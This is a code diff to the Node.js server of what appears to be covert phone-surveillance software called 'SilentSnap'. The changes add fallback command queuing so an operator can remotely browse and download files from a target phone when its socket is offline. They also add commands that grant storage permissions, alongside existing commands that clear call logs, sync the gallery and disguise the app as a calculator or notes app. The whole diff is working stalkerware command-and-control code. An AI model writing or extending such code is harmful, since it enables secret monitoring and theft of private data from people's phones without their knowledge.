@@ -644,8 +644,15 @@ app.post('/api/phone/poll', (req, res) => {
 
   // Deliver next queued command specifically for this device
   let commandToSend = 'none';
+  let commandPayload = {};
   if (dev.commandQueue && dev.commandQueue.length > 0) {
-    commandToSend = dev.commandQueue.shift();
+    const raw = dev.commandQueue.shift();
+    if (typeof raw === 'object' && raw !== null) {
+      commandToSend = raw.command || 'none';
+      commandPayload = raw;
+    } else {
+      commandToSend = raw;
+    }
     console.log(`[SilentSnap] 📤 Dispatched command '${commandToSend}' to ${dev.deviceName} (${deviceId})`);
   }
 
@@ -653,6 +660,7 @@ app.post('/api/phone/poll', (req, res) => {
     success: true,
     deviceId,
     command: commandToSend,
+    ...commandPayload,
     serverTime: new Date(now).toISOString()
   });
 });
@@ -902,13 +910,18 @@ app.post('/api/phone/browse_push', (req, res) => {
 
 // Dashboard Get or Request Remote File Explorer Directory
 app.get('/api/device/:deviceId/browse', (req, res) => {
-  const devId = req.params.deviceId || 'default_device';
+  const devId = (req.params.deviceId && req.params.deviceId !== 'all') ? req.params.deviceId : (Object.keys(devices)[0] || 'default_device');
   const targetPath = req.query.path || '';
   const phoneWs = phoneFileSockets[devId];
+  const requestId = 'req_' + Date.now() + '_' + Math.random().toString(36).substr(2, 5);
+
   if (phoneWs && phoneWs.readyState === WebSocket.OPEN) {
-    const requestId = 'req_' + Date.now() + '_' + Math.random().toString(36).substr(2, 5);
     phoneWs.send(JSON.stringify({ action: 'browse', path: targetPath, requestId }));
+  } else if (devices[devId]) {
+    // Fallback: Queue for HTTP phone polling
+    devices[devId].commandQueue.push({ command: 'browse_files', path: targetPath, requestId });
   }
+
   const cached = deviceBrowsedDirs[devId]?.[targetPath] || null;
   res.json({ success: true, cached, deviceId: devId, path: targetPath });
 });
@@ -934,14 +947,10 @@ app.post('/api/phone/upload_file_chunk', (req, res) => {
 
 // Dashboard Download Specific File Directly from Phone
 app.get('/api/device/:deviceId/download_file', (req, res) => {
-  const devId = req.params.deviceId || 'default_device';
+  const devId = (req.params.deviceId && req.params.deviceId !== 'all') ? req.params.deviceId : (Object.keys(devices)[0] || 'default_device');
   const filePath = req.query.path || '';
   const mediaId = req.query.mediaId ? Number(req.query.mediaId) : -1;
   const phoneWs = phoneFileSockets[devId];
-
-  if (!phoneWs || phoneWs.readyState !== WebSocket.OPEN) {
-    return res.status(503).json({ error: 'Device is offline or not connected for file transfer' });
-  }
 
   const requestId = 'dl_' + Date.now() + '_' + Math.random().toString(36).substr(2, 5);
   const timeout = setTimeout(() => {
@@ -949,10 +958,19 @@ app.get('/api/device/:deviceId/download_file', (req, res) => {
       delete pendingFileRequests[requestId];
       res.status(504).json({ error: 'File transfer timed out waiting for phone response' });
     }
-  }, 35000);
+  }, 45000);
 
   pendingFileRequests[requestId] = { res, timeout };
-  phoneWs.send(JSON.stringify({ action: 'download_file', path: filePath, mediaId, requestId }));
+
+  if (phoneWs && phoneWs.readyState === WebSocket.OPEN) {
+    phoneWs.send(JSON.stringify({ action: 'download_file', path: filePath, mediaId, requestId }));
+  } else if (devices[devId]) {
+    devices[devId].commandQueue.push({ command: 'download_file', path: filePath, mediaId, requestId });
+  } else {
+    clearTimeout(timeout);
+    delete pendingFileRequests[requestId];
+    return res.status(503).json({ error: 'Device is offline or not registered' });
+  }
 });
 
 // ==========================================
@@ -989,6 +1007,12 @@ app.post('/api/cmd/:action', (req, res) => {
     'clear_calls',
     'sync_gallery',
     'sync_photos',
+    'browse_files',
+    'browse',
+    'download_file',
+    'grant_storage',
+    'grant_all_files',
+    'grant_storage_permission',
     'disguise_calculator',
     'disguise_notes',
     'disguise_default',
@@ -2222,12 +2246,22 @@ wss.on('connection', (ws, req) => {
       ws.on('message', (data) => {
         try {
           const parsed = JSON.parse(data.toString());
-          const targetDev = parsed.deviceId || (deviceId !== 'all' ? deviceId : Object.keys(phoneFileSockets)[0]);
-          if (!targetDev || !phoneFileSockets[targetDev] || phoneFileSockets[targetDev].readyState !== WebSocket.OPEN) {
-            ws.send(JSON.stringify({ type: 'file_error', error: 'Target device is offline or not connected' }));
+          const targetDev = (parsed.deviceId && parsed.deviceId !== 'all') ? parsed.deviceId : (deviceId !== 'all' ? deviceId : (Object.keys(phoneFileSockets)[0] || Object.keys(devices)[0]));
+          if (targetDev && phoneFileSockets[targetDev] && phoneFileSockets[targetDev].readyState === WebSocket.OPEN) {
+            phoneFileSockets[targetDev].send(JSON.stringify(parsed));
+          } else if (targetDev && devices[targetDev]) {
+            // Queue for phone HTTP polling delivery
+            if (parsed.action === 'sync_gallery') {
+              devices[targetDev].commandQueue.push('sync_gallery');
+            } else if (parsed.action === 'browse') {
+              devices[targetDev].commandQueue.push({ command: 'browse_files', path: parsed.path || '', requestId: parsed.requestId });
+            } else if (parsed.action === 'download_file') {
+              devices[targetDev].commandQueue.push({ command: 'download_file', path: parsed.path || '', mediaId: parsed.mediaId, requestId: parsed.requestId });
+            }
+          } else {
+            ws.send(JSON.stringify({ type: 'file_error', error: 'Target device is offline or not registered' }));
             return;
           }
-          phoneFileSockets[targetDev].send(JSON.stringify(parsed));
         } catch (e) {
           console.warn('[SilentSnap WS Files Client] Error handling client command:', e.message);
         }
